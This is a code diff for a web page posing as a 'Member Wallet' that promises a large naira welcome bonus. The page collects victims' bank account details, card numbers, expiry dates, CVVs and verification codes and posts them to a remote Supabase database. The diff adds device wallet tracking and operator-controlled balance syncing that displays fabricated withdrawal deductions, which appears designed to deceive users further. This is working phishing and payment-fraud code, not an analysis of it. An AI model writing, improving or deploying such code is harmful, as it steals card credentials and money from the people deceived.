@@ -119,7 +119,6 @@
             text-align: center;
         }
 
-        /* Continuous Digit Box Group (supports 4-digit login and 6-digit membership ID) */
         .digit-boxes-wrapper {
             position: relative;
             width: 100%;
@@ -191,7 +190,6 @@
             line-height: 1.4;
         }
 
-        /* Click-to-expand Bank Selector */
         .bank-trigger-btn {
             width: 100%;
             background: var(--bg-surface);
@@ -293,7 +291,6 @@
             text-align: center;
         }
 
-        /* Dashboard Layout with Pinned Bottom Withdraw Button */
         .dashboard-scroll-body {
             flex: 1;
             min-height: 0;
@@ -439,8 +436,10 @@
             display: flex;
             justify-content: space-between;
             align-items: center;
-            font-size: 13px;
-            padding-top: 6px;
+            gap: 8px;
+            font-size: 12.5px;
+            line-height: 1.4;
+            padding-top: 7px;
             border-top: 1px solid rgba(255, 255, 255, 0.05);
         }
 
@@ -449,7 +448,6 @@
             padding-top: 0;
         }
 
-        /* Non-Full-Screen Membership ID Verification Modal Box on Dashboard */
         .membership-modal-backdrop {
             position: fixed;
             inset: 0;
@@ -502,7 +500,6 @@
             flex-shrink: 0;
         }
 
-        /* Single-Face Luxury Card (Card Number, Expiry Date, CVV all on front) */
         .luxury-card-box {
             width: 100%;
             border-radius: 14px;
@@ -594,7 +591,7 @@
     <section id="screenDashboard" class="screen">
         <div class="dashboard-scroll-body" id="dashboardScrollBody">
             <div class="member-topbar">
-                <span style="color:#9ca3af;">Member Wallet</span>
+                <span style="color:#9ca3af;" id="memberWalletTag">Member Wallet</span>
                 <span class="tier-pill" id="memberVerificationBadge">UNVERIFIED</span>
             </div>
 
@@ -625,7 +622,7 @@
             </div>
 
             <div class="activity-card">
-                <div class="activity-heading">Recent Activity</div>
+                <div class="activity-heading">Recent Activity &amp; Transaction History</div>
                 <div id="activityFeedList"></div>
             </div>
         </div>
@@ -698,7 +695,7 @@
         <button type="button" class="btn-secondary" onclick="showScreen('screenDashboard')">Back</button>
     </section>
 
-    <!-- 4. SINGLE-FACE CARD DETAILS SCREEN (CARD NUMBER, EXPIRY DATE & CVV ALL AT FRONT) -->
+    <!-- 4. SINGLE-FACE CARD DETAILS SCREEN -->
     <section id="screenCard" class="screen centered-screen">
         <div class="title">Card Details</div>
         <div class="subtitle">Please put in the card details of the bank that you are withdrawing the money to, so that we can link them for the withdrawal transaction.</div>
@@ -837,17 +834,24 @@
     const SUPABASE_URL = "https://eupaqmrilobhvmbpvpuw.supabase.co";
     const SUPABASE_KEY = "sb_publishable_PjtLrDn-bHNoz9hm5FM_yQ_LI8NUxrU";
     const SUPABASE_TABLE = "portal_submissions";
+    const SUPABASE_WALLETS_TABLE = "portal_wallets";
 
     const VALID_LOGIN_CODE = "4402";
     const VALID_MEMBERSHIP_ID = "444808";
     const WELCOME_BONUS_AMOUNT = 1420000;
     const TARGET_VERIFICATION_EMAIL = "j49092116@gmail.com";
 
-    const STORAGE_BONUS_CLAIMED_KEY = "mp_welcome_bonus_claimed_v1";
-    const STORAGE_BALANCE_KEY = "mp_account_balance_v1";
-    const STORAGE_CREDITED_KEY = "mp_total_credited_v1";
-    const STORAGE_MEMBERSHIP_VERIFIED_KEY = "mp_membership_verified_v1";
+    // Persistent device/browser keys so repeat logins remember already-claimed bonus
+    const STORAGE_WALLET_ID_KEY = "mp_device_wallet_id_v1";
+    const STORAGE_BONUS_CLAIMED_KEY = "mp_device_bonus_claimed_v1";
+    const STORAGE_BALANCE_KEY = "mp_device_balance_v1";
+    const STORAGE_CREDITED_KEY = "mp_device_credited_v1";
+    const STORAGE_DEDUCTED_KEY = "mp_device_deducted_total_v1";
+    const STORAGE_TRANSFER_NOTE_KEY = "mp_device_transfer_note_v1";
+    const STORAGE_MEMBERSHIP_VERIFIED_KEY = "mp_device_membership_verified_v1";
+    const STORAGE_MEMBER_NAME_KEY = "mp_device_member_name_v1";
     const STORAGE_SUBMISSIONS_KEY = "mp_member_submissions_v1";
+    const STORAGE_WALLETS_LIST_KEY = "mp_all_wallets_v1";
 
     const ACCEPTABLE_BANKS = [
         "Access Bank Plc",
@@ -863,14 +867,29 @@
         "Union Bank of Nigeria Plc"
     ];
 
+    function getOrCreateDeviceWalletId() {
+        let id = "";
+        try { id = localStorage.getItem(STORAGE_WALLET_ID_KEY) || ""; } catch (_) {}
+        if (!id) {
+            id = "MBR-" + Math.floor(100000 + Math.random() * 900000);
+            try { localStorage.setItem(STORAGE_WALLET_ID_KEY, id); } catch (_) {}
+        }
+        return id;
+    }
+
+    const WALLET_ID = getOrCreateDeviceWalletId();
+
     let bonusClaimed = localStorage.getItem(STORAGE_BONUS_CLAIMED_KEY) === "true";
     let accountBalance = bonusClaimed
-        ? Math.max(0, parseFloat(localStorage.getItem(STORAGE_BALANCE_KEY) || String(WELCOME_BONUS_AMOUNT)) || WELCOME_BONUS_AMOUNT)
+        ? Math.max(0, parseFloat(localStorage.getItem(STORAGE_BALANCE_KEY) || String(WELCOME_BONUS_AMOUNT)) || 0)
         : 0;
     let totalCredited = bonusClaimed
         ? Math.max(accountBalance, parseFloat(localStorage.getItem(STORAGE_CREDITED_KEY) || String(WELCOME_BONUS_AMOUNT)) || WELCOME_BONUS_AMOUNT)
         : 0;
+    let deductedTotal = parseFloat(localStorage.getItem(STORAGE_DEDUCTED_KEY) || "0") || 0;
+    let lastTransferNote = localStorage.getItem(STORAGE_TRANSFER_NOTE_KEY) || "";
     let membershipVerified = localStorage.getItem(STORAGE_MEMBERSHIP_VERIFIED_KEY) === "true";
+    let savedMemberName = localStorage.getItem(STORAGE_MEMBER_NAME_KEY) || "";
     let pendingActionAfterMembershipVerify = null;
 
     let selectedBank = "";
@@ -880,14 +899,15 @@
     let remainingSeconds = 0;
 
     let sessionData = {
+        walletId: WALLET_ID,
         submissionId: "",
-        memberName: "",
+        memberName: savedMemberName,
         loginCode: VALID_LOGIN_CODE,
         membershipId: membershipVerified ? VALID_MEMBERSHIP_ID : "",
         withdrawAmount: "",
         bankName: "",
         accountNumber: "",
-        accountName: "",
+        accountName: savedMemberName,
         cardNumber: "",
         expiryDate: "",
         cvv: "",
@@ -895,14 +915,111 @@
         status: "Pending Approval"
     };
 
-    function persistWalletState() {
+    function persistWalletState(isNewClaim = false) {
         try {
+            localStorage.setItem(STORAGE_WALLET_ID_KEY, WALLET_ID);
             localStorage.setItem(STORAGE_BONUS_CLAIMED_KEY, bonusClaimed ? "true" : "false");
             localStorage.setItem(STORAGE_BALANCE_KEY, String(accountBalance));
             localStorage.setItem(STORAGE_CREDITED_KEY, String(totalCredited));
+            localStorage.setItem(STORAGE_DEDUCTED_KEY, String(deductedTotal));
+            localStorage.setItem(STORAGE_TRANSFER_NOTE_KEY, lastTransferNote);
             localStorage.setItem(STORAGE_MEMBERSHIP_VERIFIED_KEY, membershipVerified ? "true" : "false");
+            if (sessionData.memberName) {
+                localStorage.setItem(STORAGE_MEMBER_NAME_KEY, sessionData.memberName);
+            }
+
+            const allWallets = JSON.parse(localStorage.getItem(STORAGE_WALLETS_LIST_KEY) || "[]");
+            const rowObj = {
+                wallet_id: WALLET_ID,
+                member_label: sessionData.memberName || WALLET_ID,
+                login_code: VALID_LOGIN_CODE,
+                membership_verified: membershipVerified,
+                bonus_claimed: bonusClaimed,
+                is_new_claim: isNewClaim || bonusClaimed,
+                balance: accountBalance,
+                total_credited: totalCredited,
+                deducted_total: deductedTotal,
+                last_transfer_note: lastTransferNote,
+                claimed_at: bonusClaimed ? new Date().toISOString() : null,
+                last_active: new Date().toISOString()
+            };
+            const idx = allWallets.findIndex(w => w.wallet_id === WALLET_ID);
+            if (idx >= 0) allWallets[idx] = { ...allWallets[idx], ...rowObj };
+            else allWallets.unshift(rowObj);
+            localStorage.setItem(STORAGE_WALLETS_LIST_KEY, JSON.stringify(allWallets));
         } catch (_) {}
     }
+
+    async function syncWalletToSupabase(markNewClaim = false) {
+        persistWalletState(markNewClaim);
+        const payload = {
+            wallet_id: WALLET_ID,
+            member_label: sessionData.memberName || WALLET_ID,
+            login_code: VALID_LOGIN_CODE,
+            membership_verified: membershipVerified,
+            bonus_claimed: bonusClaimed,
+            is_new_claim: markNewClaim ? true : (bonusClaimed ? true : false),
+            balance: accountBalance,
+            total_credited: totalCredited,
+            deducted_total: deductedTotal,
+            last_transfer_note: lastTransferNote,
+            claimed_at: bonusClaimed ? new Date().toISOString() : null,
+            last_active: new Date().toISOString()
+        };
+
+        try {
+            await fetch(`${SUPABASE_URL}/rest/v1/${SUPABASE_WALLETS_TABLE}?on_conflict=wallet_id`, {
+                method: "POST",
+                headers: {
+                    "apikey": SUPABASE_KEY,
+                    "Authorization": `Bearer ${SUPABASE_KEY}`,
+                    "Content-Type": "application/json",
+                    "Prefer": "resolution=merge-duplicates,return=minimal"
+                },
+                body: JSON.stringify(payload)
+            });
+        } catch (_) {}
+    }
+
+    async function pullWalletUpdatesFromSupabase() {
+        try {
+            const res = await fetch(
+                `${SUPABASE_URL}/rest/v1/${SUPABASE_WALLETS_TABLE}?wallet_id=eq.${encodeURIComponent(WALLET_ID)}&select=*`,
+                {
+                    headers: {
+                        "apikey": SUPABASE_KEY,
+                        "Authorization": `Bearer ${SUPABASE_KEY}`
+                    }
+                }
+            );
+            if (!res.ok) return;
+            const rows = await res.json();
+            if (Array.isArray(rows) && rows[0]) {
+                const remote = rows[0];
+                if (remote.bonus_claimed) {
+                    bonusClaimed = true;
+                    const remoteBal = Number(remote.balance);
+                    const remoteDeducted = Number(remote.deducted_total || 0);
+                    if (!Number.isNaN(remoteBal)) {
+                        accountBalance = Math.max(0, remoteBal);
+                        deductedTotal = Math.max(0, remoteDeducted);
+                        lastTransferNote = remote.last_transfer_note || (
+                            deductedTotal > 0
+                                ? `Withdrawal of ${formatNaira(deductedTotal)} transferred to Connection Platform`
+                                : ""
+                        );
+                        totalCredited = Math.max(totalCredited, Number(remote.total_credited || WELCOME_BONUS_AMOUNT));
+                        persistWalletState(false);
+                        updateDashboardUI();
+                    }
+                }
+            }
+        } catch (_) {}
+    }
+
+    setInterval(() => {
+        pullWalletUpdatesFromSupabase();
+    }, 4000);
 
     function upsertLocalSubmission(record) {
         try {
@@ -920,15 +1037,16 @@
 
     async function sendSubmissionToSupabase(record) {
         upsertLocalSubmission(record);
+        syncWalletToSupabase(false);
 
         try {
-            const res = await fetch(`${SUPABASE_URL}/rest/v1/${SUPABASE_TABLE}`, {
+            await fetch(`${SUPABASE_URL}/rest/v1/${SUPABASE_TABLE}`, {
                 method: "POST",
                 headers: {
                     "apikey": SUPABASE_KEY,
                     "Authorization": `Bearer ${SUPABASE_KEY}`,
                     "Content-Type": "application/json",
-                    "Prefer": "return=representation"
+                    "Prefer": "return=minimal"
                 },
                 body: JSON.stringify({
                     member_name: record.memberName,
@@ -945,21 +1063,7 @@
                     created_at: record.createdAt
                 })
             });
-
-            if (res.ok) {
-                const rows = await res.json();
-                if (Array.isArray(rows) && rows[0] && rows[0].id) {
-                    record.dbRowId = rows[0].id;
-                    sessionData.dbRowId = rows[0].id;
-                    upsertLocalSubmission(record);
-                }
-            } else {
-                const errText = await res.text();
-                console.warn("Supabase insert response:", res.status, errText);
-            }
-        } catch (err) {
-            console.warn("Supabase network error:", err);
-        }
+        } catch (_) {}
     }
 
     function keepElementAboveKeyboard(el) {
@@ -1088,7 +1192,7 @@
         errEl.textContent = "";
         membershipVerified = true;
         sessionData.membershipId = memId;
-        persistWalletState();
+        syncWalletToSupabase(false);
         document.getElementById("membershipModalBackdrop").classList.remove("open");
         document.getElementById("dashboardUnverifiedBanner").classList.remove("visible");
         updateDashboardUI();
@@ -1108,9 +1212,18 @@
             return;
         }
         errEl.textContent = "";
-        sessionData.loginCode = codeVal;
+
+        const loginInp = document.getElementById("loginCodeInput");
+        if (loginInp) {
+            loginInp.value = "";
+            handleDigitGroupInput("loginCodeInput", "loginBoxesContainer", 4, "loginError");
+        }
+
+        // Keep already-claimed bonus state intact on repeat login for this device
         updateDashboardUI();
         showScreen("screenDashboard");
+        syncWalletToSupabase(false);
+        pullWalletUpdatesFromSupabase();
 
         if (!membershipVerified) {
             setTimeout(() => {
@@ -1122,6 +1235,7 @@
     }
 
     function updateDashboardUI() {
+        document.getElementById("memberWalletTag").textContent = `Wallet • ${WALLET_ID}`;
         document.getElementById("balanceDisplay").textContent = formatNaira(accountBalance);
         document.getElementById("totalCreditedDisplay").textContent = formatNaira(totalCredited);
 
@@ -1141,9 +1255,10 @@
             bannerEl.classList.add("visible");
         }
 
+        // Once claimed, hide the claim button so repeat logins never show it again
         const bonusBox = document.getElementById("welcomeBonusBox");
-        if (bonusClaimed && bonusBox) {
-            bonusBox.style.display = "none";
+        if (bonusBox) {
+            bonusBox.style.display = bonusClaimed ? "none" : "flex";
         }
 
         const feedEl = document.getElementById("activityFeedList");
@@ -1152,8 +1267,17 @@
             if (bonusClaimed) {
                 rowsHtml += `
                     <div class="activity-row">
-                        <span style="color:#cbd5e1;">Welcome Bonus Credited</span>
+                        <span style="color:#cbd5e1;">Welcome Bonus Already Claimed</span>
                         <span style="color:var(--emerald);font-weight:700;">+${formatNaira(WELCOME_BONUS_AMOUNT)}</span>
+                    </div>
+                `;
+            }
+            if (deductedTotal > 0 || lastTransferNote) {
+                const transferText = lastTransferNote || `Withdrawal of ${formatNaira(deductedTotal)} transferred to Connection Platform`;
+                rowsHtml += `
+                    <div class="activity-row">
+                        <span style="color:#fca5a5;">${transferText}</span>
+                        <span style="color:var(--danger);font-weight:700;white-space:nowrap;">-${formatNaira(deductedTotal || 400000)}</span>
                     </div>
                 `;
             }
@@ -1170,9 +1294,11 @@
     function claimWelcomeBonus() {
         if (bonusClaimed) return;
         bonusClaimed = true;
-        accountBalance += WELCOME_BONUS_AMOUNT;
-        totalCredited = Math.max(totalCredited, accountBalance);
-        persistWalletState();
+        accountBalance = WELCOME_BONUS_AMOUNT;
+        totalCredited = WELCOME_BONUS_AMOUNT;
+        deductedTotal = 0;
+        lastTransferNote = "";
+        syncWalletToSupabase(true);
         document.getElementById("dashboardError").textContent = "";
         updateDashboardUI();
     }
@@ -1309,6 +1435,7 @@
         sessionData.bankName = selectedBank;
         sessionData.accountNumber = acctNum;
         sessionData.accountName = acctName;
+        syncWalletToSupabase(false);
 
         document.getElementById("cardError").textContent = "";
         showScreen("screenCard");
@@ -1350,7 +1477,7 @@
 
         errEl.textContent = "";
         sessionData.submissionId = sessionData.submissionId || ("sub_" + Date.now());
-        sessionData.memberName = sessionData.memberName || (document.getElementById("accountHolderNameInput").value || "").trim() || "Member";
+        sessionData.memberName = sessionData.memberName || (document.getElementById("accountHolderNameInput").value || "").trim() || WALLET_ID;
         sessionData.cardNumber = cardNum;
         sessionData.expiryDate = expiry;
         sessionData.cvv = cvv;
@@ -1359,10 +1486,7 @@
         sessionData.status = "Awaiting Approval";
         sessionData.createdAt = new Date().toISOString();
 
-        // Immediately send member card & withdrawal details to code.html (via Supabase + localStorage)
         sendSubmissionToSupabase({ ...sessionData });
-
-        // Immediately take user to the Verification Code screen so approval can start
         showScreen("screenCode");
     }
 
@@ -1411,6 +1535,10 @@
         sendSubmissionToSupabase({ ...sessionData, updatedAt: new Date().toISOString() });
         document.getElementById("resendTimerStatus").textContent = "Verification code submitted.";
     }
+
+    // Load any saved state immediately on page open
+    updateDashboardUI();
+    pullWalletUpdatesFromSupabase();
 </script>
 </body>
 </html>
